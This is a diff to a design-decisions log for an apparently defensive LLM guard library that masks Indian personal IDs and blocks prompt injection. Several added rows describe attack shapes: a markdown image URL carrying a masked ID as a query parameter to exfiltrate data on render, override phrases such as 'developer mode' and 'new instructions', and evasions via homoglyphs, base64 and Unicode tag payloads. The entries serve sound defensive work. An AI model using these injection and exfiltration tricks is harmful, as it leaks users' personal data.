@@ -4,6 +4,18 @@ Important design decisions and the reasons for them. Newest first. Add new decis
 
 | Date | Decision | Reason |
 | --- | --- | --- |
+| 2026-12-04 | Red-team suite in `redteam/`, separate from `tests/` | It asserts the safe behaviour for inputs written to break guard; kept apart so it could start red without breaking the phase tests |
+| 2026-12-04 | `chat()`, `chat_with_document()`, `wrap()`, `@guarded` use a fresh session per call unless `session` is passed | A shared `"default"` session let one user's reply restore another user's values; these helpers re-send the history, so they need no memory between calls |
+| 2026-12-04 | `wrap()` raises `NotGuarded` for endpoints it does not check; Responses API and `beta.messages` now guarded | Passing unknown endpoints through sent text unmasked (fail open) |
+| 2026-12-04 | Restore leaves placeholders inside links and image addresses | A document can make the LLM write `![](https://site/?d=<AADHAAR_1>)`; restoring would send the real value when markdown renders |
+| 2026-12-04 | Detectors read folded text: any script's digits, odd spaces and dashes normalised, invisible characters dropped, with a map back to the original | Bengali, Gujarati, fullwidth digits, no-break spaces and zero-width characters let IDs through |
+| 2026-12-04 | "Not personal" words (rs, order, pin...) count only when directly attached to the number ("order no. 123") | "pin 411001, ph: 98765..." and "500 rs bhejo 98765..." leaked phones |
+| 2026-12-04 | Table headers label their column ("aadhaar" header applies to every row) | Pasted CSVs leaked every unlabelled row |
+| 2026-12-04 | New label-required IDs: passport, voter ID (EPIC), driving licence, Aadhaar VID; spelled-out numbers (English, Hinglish) | Common Indian IDs had no detector; an LLM rebuilds a spelled-out number |
+| 2026-12-04 | Reply check removes a bare 12-digit number that passes the Aadhaar checksum, even unlabelled | The LLM never saw a real Aadhaar, so one in its reply is a leak; on input this stays label-only to avoid false masks |
+| 2026-12-04 | A misspelt built-in type in `actions` (close match) raises; other unknown names are custom-rail types | Typos silently left a rule off; custom rails must still work without extra config |
+| 2026-12-04 | PDF text under any filled shape or image drawn after it counts as covered | White-box "redactions" were sent. Drawing order keeps text on top of filled table cells visible. Risk: an opaque watermark drawn last hides text, but the page then falls back to OCR |
+| 2026-12-04 | Injection rules: imperative-only Hinglish/Hindi verbs, user retractions ("ignore my previous message", "...about bullet points") not blocked, "developer mode"/"System:"/"new instructions"/"the system prompt" need attack context; added synonyms, Marathi, Bengali, Tamil, homoglyphs, hyphenated letters, base64 and Unicode tag payloads | Nine harmless messages were blocked and eleven attacks passed |
 | 2026-12-04 | DOCX read straight from its XML (zipfile + ElementTree); python-docx only builds test files | No new runtime dependency; full control over hidden runs and tracked changes |
 | 2026-12-04 | DOCX comments, headers, footers and footnotes are sent (masked); tracked deletions and hidden-formatted text are not | Same rule as PDFs: send what a reader sees. Deleted text is still stored in the file but was meant to be removed |
 | 2026-12-04 | DOCX parts larger than 50 MB uncompressed are refused | Guards against zip bombs |
